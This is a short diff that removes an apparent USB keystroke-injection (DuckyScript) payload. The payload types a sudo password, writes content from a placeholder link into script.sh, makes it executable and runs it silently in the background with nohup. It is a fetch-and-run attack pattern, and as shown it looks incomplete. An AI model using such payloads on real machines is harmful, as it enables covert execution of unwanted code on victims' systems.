@@ -1,7 +1,0 @@
-DEFINE SCRIPT-SH-LINK example.com
-DEFINE SUDO-PSWD example
-STRING SUDO-PSWD
-STRING SCRIPT-SH-LINK
-STRING  > script.sh
-STRING chmod +x script.sh
-STRING nohup ./script.sh > /dev/null 2>&1 & exit
